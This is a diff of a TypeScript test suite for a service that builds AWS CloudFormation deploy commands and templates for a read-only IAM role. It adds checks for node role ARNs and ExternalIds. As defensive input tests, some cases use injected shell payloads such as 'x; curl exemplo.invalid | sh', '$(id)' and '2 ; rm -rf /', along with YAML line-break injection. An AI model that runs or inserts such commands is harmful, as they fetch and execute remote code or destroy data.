@@ -32,18 +32,25 @@ import {
   isAwsConnectionWarningCode,
   isAwsReaderCapability,
   isNodeEgressIp,
+  isNodeRoleArn,
   isNodeServiceAccountId,
+  isReaderExternalId,
   isWebIdentityAudience,
   NODE_EGRESS_IPS_PLACEHOLDER,
+  NODE_ROLE_ARN_PLACEHOLDER,
   NODE_SERVICE_ACCOUNT_ID_PLACEHOLDER,
   parseAwsConnectionError,
   parseReaderRoleTags,
   prefillReaderTemplate,
+  READER_EXTERNAL_ID_PLACEHOLDER,
 } from './aws-reader.js';
 
 // Valores fictícios: conta de documentação da AWS, ID de conta de serviço inventado e IPs de documentação (RFC 5737).
 const ACCOUNT = '111122223333';
 const SERVICE_ACCOUNT = '123456789012345678901';
+// O nó na AWS (modelo 4): o papel dele numa conta fictícia da Verax e o ExternalId desta conta.
+const NODE_ROLE = 'arn:aws:iam::222222222222:role/verax/nodes/verax-node-cliente-a';
+const EXTERNAL_ID = 'verax-cliente-a-0000000001';
 
 describe('papel de leitura sem chave (PR-V3)', () => {
   it('o ARN do papel é derivado da conta: caminho /verax/ e nome fixos, como a saída RoleArn da pilha', () => {
@@ -85,6 +92,62 @@ describe('papel de leitura sem chave (PR-V3)', () => {
     expect(isNodeServiceAccountId(SERVICE_ACCOUNT)).toBe(true);
     for (const value of ['1'.repeat(20), '1'.repeat(22), `${'1'.repeat(20)}a`, ` ${SERVICE_ACCOUNT}`, '']) {
       expect(isNodeServiceAccountId(value)).toBe(false);
+    }
+  });
+
+  it('papel do nó na AWS: o caminho /verax/nodes/verax-node-, conferido por partes, sem curinga', () => {
+    const prefix = 'arn:aws:iam::222222222222:role/verax/nodes/verax-node-';
+    for (const value of [NODE_ROLE, `${prefix}${'a'.repeat(40)}`, `${prefix}0`, `${prefix}a-b-1`]) {
+      expect(isNodeRoleArn(value), value).toBe(true);
+    }
+    for (const value of [
+      '',
+      '*',
+      prefix,
+      `${prefix}${'a'.repeat(41)}`,
+      `${prefix}Cliente`,
+      `${prefix}a b`,
+      `${prefix}*`,
+      `${prefix}a\n`,
+      'arn:aws:iam::222222222222:root',
+      'arn:aws:iam::22222222222:role/verax/nodes/verax-node-a',
+      'arn:aws:iam::2222222222222:role/verax/nodes/verax-node-a',
+      'arn:aws:iam::*:role/verax/nodes/verax-node-a',
+      'arn:aws:iam::222222222222:role/verax-node-a',
+      'arn:aws:iam::222222222222:role/verax/nodes/outro-a',
+      'arn:aws:iam::222222222222:user/verax/nodes/verax-node-a',
+      'arn:aws:sts::222222222222:assumed-role/verax-node-a/sessao',
+      'arn:aws-cn:iam::222222222222:role/verax/nodes/verax-node-a',
+      ` ${NODE_ROLE}`,
+      `${NODE_ROLE},${NODE_ROLE}`,
+    ]) {
+      expect(isNodeRoleArn(value), value).toBe(false);
+    }
+  });
+
+  it('ExternalId: de 16 a 64 letras, números e hífen, começando por letra ou número', () => {
+    for (const value of [
+      EXTERNAL_ID,
+      'a'.repeat(16),
+      'A'.repeat(64),
+      '0123456789abcdef',
+      'Ab-0000000000000',
+    ]) {
+      expect(isReaderExternalId(value), value).toBe(true);
+    }
+    for (const value of [
+      '',
+      'a'.repeat(15),
+      'a'.repeat(65),
+      `-${EXTERNAL_ID}`,
+      `${EXTERNAL_ID} `,
+      'verax_cliente_a_0001',
+      'verax cliente a 01',
+      `${EXTERNAL_ID}*`,
+      `${EXTERNAL_ID}\n`,
+      "verax-cliente-a-'0001",
+    ]) {
+      expect(isReaderExternalId(value), value).toBe(false);
     }
   });
 
@@ -167,7 +230,7 @@ describe('papel de leitura sem chave (PR-V3)', () => {
     ]);
   });
 
-  it('o comando da CLI leva os três valores do nó, as três autorizações e os buckets da conta, como o README', () => {
+  it('o comando da CLI do nó no Google leva os três valores dele, as quatro autorizações e os buckets da conta', () => {
     expect(
       awsReaderDeployCommand({
         nodeServiceAccountId: SERVICE_ACCOUNT,
@@ -186,12 +249,79 @@ describe('papel de leitura sem chave (PR-V3)', () => {
         '    ReadAwsServiceLogs=true \\',
         '    ReadSecurityFindings=true \\',
         '    ReadTaggedLogGroups=true \\',
+        '    ReadRuntimeHealth=true \\',
         '    LogBucketArns=arn:aws:s3:::trilha-111122223333,arn:aws:s3:::guardduty-111122223333',
       ].join('\n'),
     );
   });
 
-  it('o comando leva sempre as três autorizações, com true ou false: rodar de novo tira a que foi desligada', () => {
+  it('o comando do nó na AWS leva o papel dele e o ExternalId, sem a conta de serviço nem o audience, como o README', () => {
+    expect(
+      awsReaderDeployCommand({
+        nodeServiceAccountId: null,
+        nodeRoleArn: NODE_ROLE,
+        externalId: EXTERNAL_ID,
+        egressIps: ['203.0.113.10/32'],
+        audience: AWS_READER_AUDIENCE,
+        buckets: [],
+      }),
+    ).toBe(
+      [
+        'aws cloudformation deploy --stack-name verax-control-reader \\',
+        '  --template-file verax-control-reader.yaml --capabilities CAPABILITY_NAMED_IAM \\',
+        '  --parameter-overrides \\',
+        '    NodeRoleArn=arn:aws:iam::222222222222:role/verax/nodes/verax-node-cliente-a \\',
+        '    ExternalId=verax-cliente-a-0000000001 \\',
+        '    NodeEgressIps=203.0.113.10/32 \\',
+        '    ReadAwsServiceLogs=true \\',
+        '    ReadSecurityFindings=true \\',
+        '    ReadTaggedLogGroups=true \\',
+        '    ReadRuntimeHealth=true \\',
+        '    LogBucketArns=""',
+      ].join('\n'),
+    );
+    // Com as duas identidades (a troca do nó), as quatro linhas de quem entra.
+    const both = awsReaderDeployCommand({
+      nodeServiceAccountId: SERVICE_ACCOUNT,
+      nodeRoleArn: NODE_ROLE,
+      externalId: EXTERNAL_ID,
+      egressIps: ['203.0.113.10/32'],
+      audience: AWS_READER_AUDIENCE,
+      buckets: [],
+    });
+    expect(both.split('\n').slice(3, 8)).toEqual([
+      `    NodeServiceAccountId=${SERVICE_ACCOUNT} \\`,
+      `    NodeRoleArn=${NODE_ROLE} \\`,
+      `    ExternalId=${EXTERNAL_ID} \\`,
+      '    NodeEgressIps=203.0.113.10/32 \\',
+      `    Audience=${AWS_READER_AUDIENCE} \\`,
+    ]);
+  });
+
+  it('no nó na AWS, um papel ou um ExternalId fora do formato vira o marcador, nunca o texto recebido', () => {
+    const command = (nodeRoleArn: string | null, externalId: string | null) =>
+      awsReaderDeployCommand({
+        nodeServiceAccountId: null,
+        nodeRoleArn,
+        externalId,
+        egressIps: ['203.0.113.10/32'],
+        audience: AWS_READER_AUDIENCE,
+        buckets: [],
+      });
+    const hostile = command(`${NODE_ROLE} $(id)`, 'x; curl exemplo.invalid | sh #000');
+    expect(hostile).toContain(`    NodeRoleArn=${NODE_ROLE_ARN_PLACEHOLDER} \\`);
+    expect(hostile).toContain(`    ExternalId=${READER_EXTERNAL_ID_PLACEHOLDER} \\`);
+    for (const fragment of ['curl', '$(id)', ';', '|']) expect(hostile).not.toContain(fragment);
+    // O papel sem o ExternalId (ou o contrário): o que falta vai como marcador, e a pilha recusa até ele ser trocado.
+    expect(command(NODE_ROLE, null)).toContain(`    ExternalId=${READER_EXTERNAL_ID_PLACEHOLDER} \\`);
+    expect(command(null, EXTERNAL_ID)).toContain(`    NodeRoleArn=${NODE_ROLE_ARN_PLACEHOLDER} \\`);
+    // Sem a identidade do Google, nem a conta de serviço nem o audience entram.
+    for (const parameter of ['NodeServiceAccountId=', 'Audience=']) {
+      expect(command(NODE_ROLE, EXTERNAL_ID)).not.toContain(parameter);
+    }
+  });
+
+  it('o comando leva sempre as quatro autorizações, com true ou false: rodar de novo tira a que foi desligada', () => {
     const command = (capabilities?: readonly AwsReaderCapability[]) =>
       awsReaderDeployCommand({
         nodeServiceAccountId: SERVICE_ACCOUNT,
@@ -201,23 +331,32 @@ describe('papel de leitura sem chave (PR-V3)', () => {
         ...(capabilities !== undefined && { capabilities }),
       })
         .split('\n')
-        .slice(6, 9);
+        .slice(6, 10);
     const all = [
       '    ReadAwsServiceLogs=true \\',
       '    ReadSecurityFindings=true \\',
       '    ReadTaggedLogGroups=true \\',
+      '    ReadRuntimeHealth=true \\',
     ];
     expect(command()).toEqual(all);
-    expect(command(['discovery', 'service-logs', 'findings', 'log-groups'])).toEqual(all);
+    expect(command([...AWS_READER_CAPABILITIES])).toEqual(all);
     expect(command(['discovery', 'findings'])).toEqual([
       '    ReadAwsServiceLogs=false \\',
       '    ReadSecurityFindings=true \\',
       '    ReadTaggedLogGroups=false \\',
+      '    ReadRuntimeHealth=false \\',
+    ]);
+    expect(command(['runtime'])).toEqual([
+      '    ReadAwsServiceLogs=false \\',
+      '    ReadSecurityFindings=false \\',
+      '    ReadTaggedLogGroups=false \\',
+      '    ReadRuntimeHealth=true \\',
     ]);
     expect(command([])).toEqual([
       '    ReadAwsServiceLogs=false \\',
       '    ReadSecurityFindings=false \\',
       '    ReadTaggedLogGroups=false \\',
+      '    ReadRuntimeHealth=false \\',
     ]);
     // Um texto qualquer na lista não entra no comando: só os nomes conhecidos contam.
     const hostile = command(['log-groups', 'x; curl exemplo.invalid | sh' as AwsReaderCapability]);
@@ -225,6 +364,7 @@ describe('papel de leitura sem chave (PR-V3)', () => {
       '    ReadAwsServiceLogs=false \\',
       '    ReadSecurityFindings=false \\',
       '    ReadTaggedLogGroups=true \\',
+      '    ReadRuntimeHealth=false \\',
     ]);
   });
 
@@ -294,6 +434,7 @@ describe('papel de leitura sem chave (PR-V3)', () => {
       'ReadAwsServiceLogs=false',
       'ReadSecurityFindings=true',
       'ReadTaggedLogGroups=false',
+      'ReadRuntimeHealth=false',
       'LogBucketArns=arn:aws:s3:::trilha-111122223333',
     ]) {
       expect(prefilled).toContain(`    ${parameter}`);
@@ -367,15 +508,23 @@ describe('papel de leitura sem chave (PR-V3)', () => {
   });
 });
 
-describe('modelo 3 do papel de leitura: versão, capacidades e etiquetas', () => {
+describe('modelo 4 do papel de leitura: versão, capacidades e etiquetas', () => {
   it('as constantes são as do template: a versão, as capacidades na ordem da etiqueta e o parâmetro de cada autorização', () => {
-    expect(AWS_READER_TEMPLATE_VERSION).toBe(3);
-    expect(AWS_READER_CAPABILITIES).toEqual(['discovery', 'service-logs', 'findings', 'log-groups']);
-    expect(AWS_READER_AUTHORIZATIONS).toEqual(['service-logs', 'findings', 'log-groups']);
+    expect(AWS_READER_TEMPLATE_VERSION).toBe(4);
+    // A capacidade nova entra no fim: a ordem da etiqueta dos papéis que já existem não muda.
+    expect(AWS_READER_CAPABILITIES).toEqual([
+      'discovery',
+      'service-logs',
+      'findings',
+      'log-groups',
+      'runtime',
+    ]);
+    expect(AWS_READER_AUTHORIZATIONS).toEqual(['service-logs', 'findings', 'log-groups', 'runtime']);
     expect(AWS_READER_CAPABILITY_PARAMETERS).toEqual({
       'service-logs': 'ReadAwsServiceLogs',
       findings: 'ReadSecurityFindings',
       'log-groups': 'ReadTaggedLogGroups',
+      runtime: 'ReadRuntimeHealth',
     });
     expect(AWS_READER_ROLE_TAGS).toEqual({
       template: 'verax-control:template',
@@ -405,16 +554,22 @@ describe('modelo 3 do papel de leitura: versão, capacidades e etiquetas', () =>
         "              - !If [ReadsServiceLogs, ' service-logs', '']",
         "              - !If [ReadsFindings, ' findings', '']",
         "              - !If [ReadsLogGroups, ' log-groups', '']",
+        "              - !If [ReadsRuntimeHealth, ' runtime', '']",
         '',
       ].join('\n'),
     );
+    // Os parâmetros de quem entra: as duas identidades, vazias por padrão, e o IP, obrigatório.
+    for (const parameter of ['NodeServiceAccountId', 'NodeRoleArn', 'ExternalId']) {
+      expect(template).toContain(`  ${parameter}:\n    Type: String\n`);
+    }
   });
 
   it('o valor da etiqueta: a descoberta sempre, na ordem fixa, separado por espaço (o IAM recusa vírgula)', () => {
     expect(AWS_READER_CAPABILITIES_SEPARATOR).toBe(' ');
     expect(awsReaderCapabilitiesTagValue([...AWS_READER_CAPABILITIES])).toBe(
-      'discovery service-logs findings log-groups',
+      'discovery service-logs findings log-groups runtime',
     );
+    expect(awsReaderCapabilitiesTagValue(['runtime', 'findings'])).toBe('discovery findings runtime');
     expect(awsReaderCapabilitiesTagValue(['log-groups', 'findings'])).toBe('discovery findings log-groups');
     expect(awsReaderCapabilitiesTagValue([])).toBe('discovery');
     // O que o IAM aceita no valor de uma etiqueta: letras, números, espaço e _ . : / = + - @.
@@ -443,6 +598,9 @@ describe('modelo 3 do papel de leitura: versão, capacidades e etiquetas', () =>
       ['log-groups'],
       ['service-logs', 'log-groups'],
       ['service-logs', 'findings', 'log-groups'],
+      ['runtime'],
+      ['findings', 'runtime'],
+      ['service-logs', 'findings', 'log-groups', 'runtime'],
     ];
     for (const granted of subsets) {
       const tags = [
@@ -451,10 +609,17 @@ describe('modelo 3 do papel de leitura: versão, capacidades e etiquetas', () =>
         { Key: AWS_READER_ROLE_TAGS.capabilities, Value: awsReaderCapabilitiesTagValue(granted) },
       ];
       expect(parseReaderRoleTags(tags)).toEqual({
-        templateVersion: 3,
+        templateVersion: 4,
         capabilities: ['discovery', ...granted],
       });
     }
+    // O papel do modelo 3 (sem a saúde da operação): a versão dele, e nenhuma capacidade a mais.
+    expect(
+      parseReaderRoleTags([
+        { Key: AWS_READER_ROLE_TAGS.template, Value: '3' },
+        { Key: AWS_READER_ROLE_TAGS.capabilities, Value: 'discovery service-logs findings log-groups' },
+      ]),
+    ).toEqual({ templateVersion: 3, capabilities: ['discovery', 'service-logs', 'findings', 'log-groups'] });
   });
 
   it('as etiquetas vêm da conta do cliente: só a versão em número e os nomes conhecidos contam', () => {
@@ -464,9 +629,9 @@ describe('modelo 3 do papel de leitura: versão, capacidades e etiquetas', () =>
         ...(capabilities === undefined ? [] : [{ Key: 'verax-control:capabilities', Value: capabilities }]),
       ]);
     // Um modelo mais novo que este painel: a versão é a da etiqueta, e uma capacidade que ele não conhece é ignorada.
-    expect(parse('3', 'discovery findings response')).toEqual({
-      templateVersion: 3,
-      capabilities: ['discovery', 'findings'],
+    expect(parse('5', 'discovery findings response runtime')).toEqual({
+      templateVersion: 5,
+      capabilities: ['discovery', 'findings', 'runtime'],
     });
     // A versão fora do formato: null, e as capacidades continuam lidas.
     for (const version of ['', '0', '02', '2.0', 'v2', '-2', '2 ; rm -rf /', '99999', '２']) {
@@ -581,20 +746,25 @@ describe('template preenchido do botão "Conectar com AWS"', () => {
     return 'sem erro';
   };
 
-  it('os parâmetros que o preenchimento toca existem no template, e são só estes sete', () => {
+  it('os parâmetros que o preenchimento toca existem no template, e são só estes dez', () => {
     expect(AWS_READER_PREFILLED_PARAMETERS).toEqual([
       'NodeServiceAccountId',
+      'NodeRoleArn',
+      'ExternalId',
       'NodeEgressIps',
       'Audience',
       'ReadAwsServiceLogs',
       'ReadSecurityFindings',
       'ReadTaggedLogGroups',
+      'ReadRuntimeHealth',
       'LogBucketArns',
     ]);
     const defaults = parameterDefaults(template);
     for (const parameter of AWS_READER_PREFILLED_PARAMETERS) expect(defaults.has(parameter)).toBe(true);
-    // O template, sem preencher: quem entra no papel não tem padrão, e as três autorizações vêm ligadas.
-    expect(defaults.get('NodeServiceAccountId')).toBeUndefined();
+    // O template, sem preencher: as identidades do nó vazias, o IP sem padrão, e as autorizações ligadas.
+    for (const parameter of ['NodeServiceAccountId', 'NodeRoleArn', 'ExternalId']) {
+      expect(defaults.get(parameter)).toBe("''");
+    }
     expect(defaults.get('NodeEgressIps')).toBeUndefined();
     expect(defaults.get('Audience')).toBe(AWS_READER_AUDIENCE);
     for (const parameter of Object.values(AWS_READER_CAPABILITY_PARAMETERS)) {
@@ -603,14 +773,12 @@ describe('template preenchido do botão "Conectar com AWS"', () => {
     expect(defaults.get('LogBucketArns')).toBe("''");
   });
 
-  it('só mudam as linhas Default dos parâmetros do nó: duas entram, a do audience é trocada, e o resto fica igual', () => {
+  it('só mudam as linhas Default dos parâmetros do nó no Google: o IP entra, a conta de serviço e o audience são trocados', () => {
     const filled = prefillReaderTemplate(template, values);
     expect(lineChanges(template, filled)).toEqual({
-      added: [
-        { after: '    Type: String', line: "    Default: '123456789012345678901'" },
-        { after: '    Type: String', line: "    Default: '203.0.113.10/32,198.51.100.7/32'" },
-      ],
+      added: [{ after: '    Type: String', line: "    Default: '203.0.113.10/32,198.51.100.7/32'" }],
       replaced: [
+        { from: "    Default: ''", to: "    Default: '123456789012345678901'" },
         {
           from: '    Default: https://control.veraxsistemas.com.br/aws-reader',
           to: "    Default: 'https://control.veraxsistemas.com.br/aws-reader'",
@@ -629,14 +797,41 @@ describe('template preenchido do botão "Conectar com AWS"', () => {
         expect(after.get(parameter)).toBe(value);
       }
     }
-    // O ID da conta de serviço vai entre aspas: sem elas, o YAML o leria como número e perderia dígitos.
-    expect(filled).toContain(
-      "  NodeServiceAccountId:\n    Type: String\n    Default: '123456789012345678901'\n",
-    );
+    // O ID da conta de serviço vai entre aspas (sem elas, o YAML o leria como número e perderia dígitos), e o nó na AWS
+    // fica vazio, como no template.
+    expect(after.get('NodeRoleArn')).toBe("''");
+    expect(after.get('ExternalId')).toBe("''");
     // Nada fora da seção dos parâmetros muda: os recursos e as saídas são os do template.
     expect(filled.slice(filled.indexOf('\nRules:\n'))).toBe(template.slice(template.indexOf('\nRules:\n')));
     // Preencher de novo o arquivo já preenchido dá o mesmo arquivo.
     expect(prefillReaderTemplate(filled, values)).toBe(filled);
+  });
+
+  it('o nó na AWS: o papel e o ExternalId entram, a conta de serviço e o audience ficam como no template', () => {
+    const aws = { ...values, nodeServiceAccountId: null, nodeRoleArn: NODE_ROLE, externalId: EXTERNAL_ID };
+    const filled = prefillReaderTemplate(template, aws);
+    expect(lineChanges(template, filled)).toEqual({
+      added: [{ after: '    Type: String', line: "    Default: '203.0.113.10/32,198.51.100.7/32'" }],
+      replaced: [
+        { from: "    Default: ''", to: `    Default: '${NODE_ROLE}'` },
+        { from: "    Default: ''", to: `    Default: '${EXTERNAL_ID}'` },
+      ],
+    });
+    const after = parameterDefaults(filled);
+    expect(after.get('NodeServiceAccountId')).toBe("''");
+    expect(after.get('NodeRoleArn')).toBe(`'${NODE_ROLE}'`);
+    expect(after.get('ExternalId')).toBe(`'${EXTERNAL_ID}'`);
+    expect(after.get('Audience')).toBe(AWS_READER_AUDIENCE);
+    // O audience nem é conferido sem o nó no Google: a linha dele não muda.
+    expect(prefillReaderTemplate(template, { ...aws, audience: 'qualquer coisa' })).toBe(filled);
+    expect(prefillReaderTemplate(filled, aws)).toBe(filled);
+    // Com as duas identidades (a troca do nó), as duas entram.
+    const both = parameterDefaults(
+      prefillReaderTemplate(template, { ...aws, nodeServiceAccountId: SERVICE_ACCOUNT }),
+    );
+    expect(both.get('NodeServiceAccountId')).toBe(`'${SERVICE_ACCOUNT}'`);
+    expect(both.get('NodeRoleArn')).toBe(`'${NODE_ROLE}'`);
+    expect(both.get('Audience')).toBe(`'${AWS_READER_AUDIENCE}'`);
   });
 
   it('as autorizações vão como true ou false, cada uma no parâmetro dela', () => {
@@ -650,23 +845,25 @@ describe('template preenchido do botão "Conectar com AWS"', () => {
         defaults.get(AWS_READER_CAPABILITY_PARAMETERS[capability]),
       );
     };
-    expect(flags()).toEqual(["'true'", "'true'", "'true'"]);
-    expect(flags([...AWS_READER_CAPABILITIES])).toEqual(["'true'", "'true'", "'true'"]);
-    expect(flags(['discovery'])).toEqual(["'false'", "'false'", "'false'"]);
-    expect(flags([])).toEqual(["'false'", "'false'", "'false'"]);
-    expect(flags(['findings'])).toEqual(["'false'", "'true'", "'false'"]);
-    expect(flags(['service-logs', 'log-groups'])).toEqual(["'true'", "'false'", "'true'"]);
+    expect(flags()).toEqual(["'true'", "'true'", "'true'", "'true'"]);
+    expect(flags([...AWS_READER_CAPABILITIES])).toEqual(["'true'", "'true'", "'true'", "'true'"]);
+    expect(flags(['discovery'])).toEqual(["'false'", "'false'", "'false'", "'false'"]);
+    expect(flags([])).toEqual(["'false'", "'false'", "'false'", "'false'"]);
+    expect(flags(['findings'])).toEqual(["'false'", "'true'", "'false'", "'false'"]);
+    expect(flags(['service-logs', 'log-groups'])).toEqual(["'true'", "'false'", "'true'", "'false'"]);
+    expect(flags(['runtime'])).toEqual(["'false'", "'false'", "'false'", "'true'"]);
     // Desligar uma autorização troca só a linha dela (além das do nó).
     const { replaced, added } = lineChanges(
       template,
-      prefillReaderTemplate(template, { ...values, capabilities: ['service-logs', 'findings'] }),
+      prefillReaderTemplate(template, { ...values, capabilities: ['service-logs', 'findings', 'runtime'] }),
     );
-    expect(added).toHaveLength(2);
+    expect(added).toHaveLength(1);
     expect(replaced.map((change) => change.to)).toEqual([
+      `    Default: '${SERVICE_ACCOUNT}'`,
       `    Default: '${AWS_READER_AUDIENCE}'`,
       "    Default: 'false'",
     ]);
-    expect(replaced[1]?.from).toBe("    Default: 'true'");
+    expect(replaced[2]?.from).toBe("    Default: 'true'");
   });
 
   it('os buckets cadastrados só entram quando a conta os tem', () => {
@@ -679,8 +876,9 @@ describe('template preenchido do botão "Conectar com AWS"', () => {
       "'arn:aws:s3:::trilha-111122223333,arn:aws:s3:::aws-waf-logs-loja'",
     );
     const { replaced, added } = lineChanges(template, filled);
-    expect(added).toHaveLength(2);
+    expect(added).toHaveLength(1);
     expect(replaced.map((change) => change.from)).toEqual([
+      "    Default: ''",
       `    Default: ${AWS_READER_AUDIENCE}`,
       "    Default: ''",
     ]);
@@ -735,6 +933,30 @@ describe('template preenchido do botão "Conectar com AWS"', () => {
     ['bucket com o ARN de tudo', { buckets: ['trilha-ok', 'arn:aws:s3:::*'] }, 'buckets'],
     ['bucket com vírgula e outro ARN', { buckets: ['trilha-ok,arn:aws:s3:::outro'] }, 'buckets'],
     ['bucket com aspas e quebra de linha', { buckets: ["trilha'\n  Outro:"] }, 'buckets'],
+    [
+      'papel do nó com uma quebra de linha e outra chave',
+      { nodeRoleArn: `${NODE_ROLE}\n    NoEcho: true`, externalId: EXTERNAL_ID },
+      'node_role',
+    ],
+    [
+      'papel do nó com curinga',
+      { nodeRoleArn: 'arn:aws:iam::*:role/verax/nodes/verax-node-a', externalId: EXTERNAL_ID },
+      'node_role',
+    ],
+    [
+      'papel do nó de outra conta inteira',
+      { nodeRoleArn: 'arn:aws:iam::222222222222:root', externalId: EXTERNAL_ID },
+      'node_role',
+    ],
+    ['papel do nó sem o ExternalId', { nodeServiceAccountId: null, nodeRoleArn: NODE_ROLE }, 'external_id'],
+    ['ExternalId sem o papel do nó', { externalId: EXTERNAL_ID }, 'node_role'],
+    ['ExternalId curto', { nodeRoleArn: NODE_ROLE, externalId: 'curto' }, 'external_id'],
+    ['ExternalId com aspas', { nodeRoleArn: NODE_ROLE, externalId: "verax-cliente-a-'0001" }, 'external_id'],
+    [
+      'nenhuma identidade do nó',
+      { nodeServiceAccountId: null, nodeRoleArn: null, externalId: null },
+      'service_account',
+    ],
   ])('recusa %s, sem devolver nada pela metade nem repetir o valor', (_name, change, problem) => {
     let error: unknown;
     try {
@@ -791,10 +1013,13 @@ describe('template preenchido do botão "Conectar com AWS"', () => {
   it('o arquivo preenchido cabe no TemplateBody do CloudFormation, e um que não coubesse é recusado', () => {
     const bytes = (text: string) => Buffer.byteLength(text, 'utf8');
     expect(bytes(template)).toBeLessThan(CLOUDFORMATION_TEMPLATE_BODY_MAX_BYTES);
-    // O pior caso do cadastro: 4 IPs e três buckets com o nome mais longo que o S3 aceita.
+    // O pior caso do cadastro: as duas identidades do nó (o papel com o nome mais longo e o ExternalId de 64), 4 IPs e
+    // três buckets com o nome mais longo que o S3 aceita.
     const longest = (index: number) => `${'b'.repeat(61)}-${index}`;
     const worst = prefillReaderTemplate(template, {
       ...values,
+      nodeRoleArn: `arn:aws:iam::222222222222:role/verax/nodes/verax-node-${'n'.repeat(40)}`,
+      externalId: 'e'.repeat(64),
       egressIps: ['203.0.113.101/32', '203.0.113.102/32', '203.0.113.103/32', '203.0.113.104/32'],
       buckets: [longest(1), longest(2), longest(3)],
     });
